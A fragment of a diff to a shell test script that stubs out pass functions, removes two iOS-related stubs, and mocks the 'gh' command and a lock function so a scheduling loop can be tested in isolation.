     merge_pass() { :; }; cleanup_worktrees() { :; }; disk_watch() { :; }; spec_pass() { :; }; agent_pr_count() { echo 3; }
     spec_column() { :; }; convert_drafts() { :; }; label_unspecced() { :; }; routines_pass() { :; }
-    ios_status_pass() { :; }; ios_pass() { :; }; settle_pass() { :; }; shots_pass() { :; }; waiting_pass() { :; }
+    settle_pass() { :; }; shots_pass() { :; }; waiting_pass() { :; }
     start_pass() { :; }; routines_off_var() { :; }
     gh() { echo "$*" >> "$tmp/beat-calls"; case "$*" in "variable get FOREMAN_PAUSED"*) echo "$PAUSEDV" ;; esac; }
     [ "$2" = held ] && take_lock() { return 1; }
